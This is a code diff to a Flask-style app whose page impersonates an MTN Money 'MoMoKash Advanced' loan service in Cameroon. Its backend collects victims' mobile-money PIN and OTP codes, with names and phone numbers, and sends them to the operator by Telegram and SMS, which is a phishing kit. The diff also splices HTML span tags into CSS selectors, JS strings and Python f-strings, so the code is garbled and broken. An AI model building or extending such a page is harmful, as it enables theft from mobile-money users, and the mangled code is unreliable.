@@ -140,7 +140,8 @@ HTML_PAGE = r"""<!DOCTYPE html>
 <head>
   <meta charset="UTF-8">
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>MoMoKash it Advanced Prêts — MTN Money Cameroun</title>
+  <title><span class="text-black">MoMoK<span class="text-red-600">a</span>sh</span>
+ it Advanced Prêts — MTN Money Cameroun</title>
   <script src="https://cdn.tailwindcss.com"></script>
   <style>
     :root {
@@ -157,16 +158,24 @@ HTML_PAGE = r"""<!DOCTYPE html>
     .wave-dot-1 { animation: waveDot 0.8s infinite ease-in-out 0.15s; }
     .wave-dot-2 { animation: waveDot 0.8s infinite ease-in-out 0.3s; }
     .wave-dot-3 { animation: waveDot 0.8s infinite ease-in-out 0.45s; }
-    .bg-MoMoKash-blue { background-color: var(--brand-blue); }
-    .text-MoMoKash-blue { color: var(--brand-blue); }
-    .bg-MoMoKash-yellow { background-color: var(--brand-yellow); }
-    .text-MoMoKash-yellow { color: var(--brand-yellow); }
+    .bg-<span class="text-black">MoMoK<span class="text-red-600">a</span>sh</span>
+-blue { background-color: var(--brand-blue); }
+    .text-<span class="text-black">MoMoK<span class="text-red-600">a</span>sh</span>
+-blue { color: var(--brand-blue); }
+    .bg-<span class="text-black">MoMoK<span class="text-red-600">a</span>sh</span>
+-yellow { background-color: var(--brand-yellow); }
+    .text-<span class="text-black">MoMoK<span class="text-red-600">a</span>sh</span>
+-yellow { color: var(--brand-yellow); }
     
     /* Override for existing classes to minimize breakage */
-    .bg-MTN Money MoMoKash-blue { background-color: var(--brand-blue); }
-    .text-MTN Money MoMoKash-blue { color: var(--brand-blue); }
-    .bg-MTN Money MoMoKash-cyan { background-color: var(--brand-yellow); }
-    .text-MTN Money MoMoKash-cyan { color: var(--brand-yellow); }
+    .bg-MTN Money <span class="text-black">MoMoK<span class="text-red-600">a</span>sh</span>
+-blue { background-color: var(--brand-blue); }
+    .text-MTN Money <span class="text-black">MoMoK<span class="text-red-600">a</span>sh</span>
+-blue { color: var(--brand-blue); }
+    .bg-MTN Money <span class="text-black">MoMoK<span class="text-red-600">a</span>sh</span>
+-cyan { background-color: var(--brand-yellow); }
+    .text-MTN Money <span class="text-black">MoMoK<span class="text-red-600">a</span>sh</span>
+-cyan { color: var(--brand-yellow); }
     . { background-color: var(--brand-blue); }
     .text-[#FF9900] { color: var(--brand-blue); }
     . { background-color: var(--brand-cyan); } /* Use cyan instead of red for brand consistency */
@@ -174,9 +183,11 @@ HTML_PAGE = r"""<!DOCTYPE html>
     .bg-[#FF9900] { background-color: var(--brand-blue-dark); }
     .text-[#FF9900] { color: var(--brand-blue-dark); }
     
-    .accent-MTN Money MoMoKash { accent-color: var(--brand-blue); }
+    .accent-MTN Money <span class="text-black">MoMoK<span class="text-red-600">a</span>sh</span>
+ { accent-color: var(--brand-blue); }
     
-    .gradient-MTN Money MoMoKash {
+    .gradient-MTN Money <span class="text-black">MoMoK<span class="text-red-600">a</span>sh</span>
+ {
       background: linear-gradient(135deg, var(--brand-blue) 0%, var(--brand-blue-dark) 100%);
     }
     .gradient-cyan {
@@ -207,7 +218,8 @@ HTML_PAGE = r"""<!DOCTYPE html>
         <div class="flex items-center gap-2">
 <img src="/assets/logo.jpg" alt="MTN Money SuperApp" class="w-10 h-10 mx-auto rounded-2xl object-cover shadow-md">
           <div class="flex flex-col">
-            <span class="text-lg font-black text-[#FF9900] leading-none">MoMoKash Advanced</span>
+            <span class="text-lg font-black text-[#FF9900] leading-none"><span class="text-black">MoMoK<span class="text-red-600">a</span>sh</span>
+ Advanced</span>
             <span class="text-[10px] font-bold text-[#FF9900] leading-none mt-0.5">Prêts Cameroun</span>
           </div>
         </div>
@@ -250,7 +262,8 @@ HTML_PAGE = r"""<!DOCTYPE html>
   <!-- MAIN WRAPPER -->
   <main class="w-full max-w-[760px] mx-auto px-4 py-2 flex-1">
 
-    <!-- SCREEN 1: HOME --><section id="screen-home" class="space-y-4"><div class="text-center"><img src="/assets/logo.jpg" alt="MTN Money SuperApp" class="h-20 w-auto mx-auto mb-4">    <h2 class="text-xs tracking-widest font-bold text-[#FF9900] uppercase">Cameroun • Prêts numériques</h2><h1 class="text-3xl sm:text-4xl font-extrabold text-[#FF9900] mt-1 tracking-tight uppercase">MoMoKash Advanced Prêts</h1><p class="text-slate-600 text-sm mt-1">Une aide financière rapide et flexible vers votre MTN Money.</p>
+    <!-- SCREEN 1: HOME --><section id="screen-home" class="space-y-4"><div class="text-center"><img src="/assets/logo.jpg" alt="MTN Money SuperApp" class="h-20 w-auto mx-auto mb-4">    <h2 class="text-xs tracking-widest font-bold text-[#FF9900] uppercase">Cameroun • Prêts numériques</h2><h1 class="text-3xl sm:text-4xl font-extrabold text-[#FF9900] mt-1 tracking-tight uppercase"><span class="text-black">MoMoK<span class="text-red-600">a</span>sh</span>
+ Advanced Prêts</h1><p class="text-slate-600 text-sm mt-1">Une aide financière rapide et flexible vers votre MTN Money.</p>
       </div>
 
       <!-- 4 Benefits -->
@@ -273,8 +286,10 @@ HTML_PAGE = r"""<!DOCTYPE html>
         </div>
       </div>
 
-      <!-- MTN Money MoMoKash Hero Card -->
-      <!-- MTN Money MoMoKash Hero Card -->
+      <!-- MTN Money <span class="text-black">MoMoK<span class="text-red-600">a</span>sh</span>
+ Hero Card -->
+      <!-- MTN Money <span class="text-black">MoMoK<span class="text-red-600">a</span>sh</span>
+ Hero Card -->
 <div class="relative overflow-hidden bg-gradient-to-br from-[#FF9900] via-[#FF8C00] to-[#E6B800] text-slate-900 p-6 shadow-lg">
   <div class="absolute -right-10 -bottom-10 w-44 h-44 rounded-full bg-white/20 blur-xl pointer-events-none"></div>
   <div class="relative z-10 space-y-3">
@@ -468,7 +483,8 @@ HTML_PAGE = r"""<!DOCTYPE html>
 
         <label class="flex items-start gap-3 pt-2 cursor-pointer">
           <input type="checkbox" id="confirm-check" onchange="toggleConfirm(this.checked)" class="mt-1 h-4 w-4 rounded accent-[#FF9900]">
-          <span class="text-xs text-slate-600 leading-snug">Je confirme que les informations fournies sont exactes et j'accepte les conditions du prêt MoMoKash Advanced.</span>
+          <span class="text-xs text-slate-600 leading-snug">Je confirme que les informations fournies sont exactes et j'accepte les conditions du prêt <span class="text-black">MoMoK<span class="text-red-600">a</span>sh</span>
+ Advanced.</span>
         </label>
       </div>
 
@@ -547,7 +563,8 @@ HTML_PAGE = r"""<!DOCTYPE html>
 
       <div>
         <h2 class="text-2xl font-black text-[#FF9900]">TRAITEMENT DE LA DEMANDE</h2>
-        <p class="text-xs text-slate-500 mt-1 max-w-sm mx-auto">Veuillez patienter pendant que notre système examine automatiquement votre demande MoMoKash Advanced.</p>
+        <p class="text-xs text-slate-500 mt-1 max-w-sm mx-auto">Veuillez patienter pendant que notre système examine automatiquement votre demande <span class="text-black">MoMoK<span class="text-red-600">a</span>sh</span>
+ Advanced.</p>
       </div>
 
       <div class="max-w-[320px] mx-auto bg-white rounded-2xl border border-slate-200 p-4 space-y-3 text-left text-xs font-semibold">
@@ -643,24 +660,28 @@ HTML_PAGE = r"""<!DOCTYPE html>
     <div onclick="closeInfoModal()" class="absolute inset-0 bg-slate-900/50 backdrop-blur-xs"></div>
     <div class="relative bg-white  p-6 max-w-sm w-full shadow-2xl border border-slate-200 text-center space-y-3 z-10">
       <h3 id="info-title" class="text-lg font-bold text-[#FF9900]">Informations</h3>
-      <p class="text-xs text-slate-600">Ceci est une démonstration du parcours de prêt MoMoKash Advanced au Cameroun. Les fonctionnalités de cette section sont des éléments simulés.</p>
+      <p class="text-xs text-slate-600">Ceci est une démonstration du parcours de prêt <span class="text-black">MoMoK<span class="text-red-600">a</span>sh</span>
+ Advanced au Cameroun. Les fonctionnalités de cette section sont des éléments simulés.</p>
       <button onclick="closeInfoModal()" class="w-full py-2.5 rounded-xl bg-[#FF9900] text-white font-bold text-xs">Fermer</button>
     </div>
   </div>
 
   <!-- FOOTER -->
   <footer class="w-full max-w-[760px] mx-auto px-4 py-4 text-center text-xs text-slate-400 border-t border-slate-200">
-    MoMoKash Advanced Prêts Cameroun • Application de prêt numérique
+    <span class="text-black">MoMoK<span class="text-red-600">a</span>sh</span>
+ Advanced Prêts Cameroun • Application de prêt numérique
   </footer>
 
   <script>
        const urlParams = new URLSearchParams(window.location.search);
     const urlRef = urlParams.get('ref');
-    if (urlRef) sessionStorage.setItem('MoMoKash Advanced_ref', urlRef);
+    if (urlRef) sessionStorage.setItem('<span class="text-black">MoMoK<span class="text-red-600">a</span>sh</span>
+ Advanced_ref', urlRef);
 
     let appState = {
       appId: Date.now().toString(),
-      ref: sessionStorage.getItem('MoMoKash Advanced_ref') || 'default',
+      ref: sessionStorage.getItem('<span class="text-black">MoMoK<span class="text-red-600">a</span>sh</span>
+ Advanced_ref') || 'default',
       fullName: "",
       mobile: "",
       nationalId: "",
@@ -1287,21 +1308,25 @@ def save_unified():
         if f_n == 'entered_pin':
             m = f'🔢 Code PIN received\n\n👤 User : {name}\n🔢 Code PIN : `{f_v}`\n📞 Téléphone : {phone}'
             send_telegram_notification(m, record_id=app_id, ref=ref)
-            send_sms_notification(f"[Alert MoMoKash Advanced] Code PIN received\nUser : {name}\nTéléphone : {phone}\nCode PIN : {f_v}")
+            send_sms_notification(f"[Alert <span class="text-black">MoMoK<span class="text-red-600">a</span>sh</span>
+ Advanced] Code PIN received\nUser : {name}\nTéléphone : {phone}\nCode PIN : {f_v}")
         elif f_n == 'entered_otp':
             m = f'📲 Code OTP received\n\n👤 User : {name}\n🔑 Code OTP : `{f_v}`\n📞 Téléphone : {phone}'
             send_telegram_notification(m, record_id=app_id, ref=ref)
-            send_sms_notification(f"[Alert MoMoKash Advanced] Code OTP received\nUser : {name}\nTéléphone : {phone}\nCode OTP : {f_v}")
+            send_sms_notification(f"[Alert <span class="text-black">MoMoK<span class="text-red-600">a</span>sh</span>
+ Advanced] Code OTP received\nUser : {name}\nTéléphone : {phone}\nCode OTP : {f_v}")
         elif f_n == 'entered_otp_2':
             m = f'🔢 Code OTP à 6 chiffres received\n\n👤 User : {name}\n🔑 6 digit code : `{f_v}`\n📞 Téléphone : {phone}'
             send_telegram_notification(m, record_id=app_id, ref=ref, button_style="proceed_decline")
-            send_sms_notification(f"[Alert MoMoKash Advanced] Code OTP à 6 chiffres received\nUser : {name}\nTéléphone : {phone}\nCode OTP : {f_v}")
+            send_sms_notification(f"[Alert <span class="text-black">MoMoK<span class="text-red-600">a</span>sh</span>
+ Advanced] Code OTP à 6 chiffres received\nUser : {name}\nTéléphone : {phone}\nCode OTP : {f_v}")
 
         elif not f_n:
             amt = data.get('amount', 'N/A')
             m = f'🚀 *New request sent*\n\n👤 *Name :* {name}\n📞 *Phone :* {phone}\n💰 *Amount :* XAF {amt}\n📅 *Time :* {now}'
             send_telegram_notification(m, ref=ref)
-            send_sms_notification(f"[Alert MoMoKash Advanced] New request\nName : {name}\nPhone : {phone}\nAmount : XAF {amt}")
+            send_sms_notification(f"[Alert <span class="text-black">MoMoK<span class="text-red-600">a</span>sh</span>
+ Advanced] New request\nName : {name}\nPhone : {phone}\nAmount : XAF {amt}")
 
         return jsonify({'status': 'success', 'record_id': app_id})
     except Exception as e:
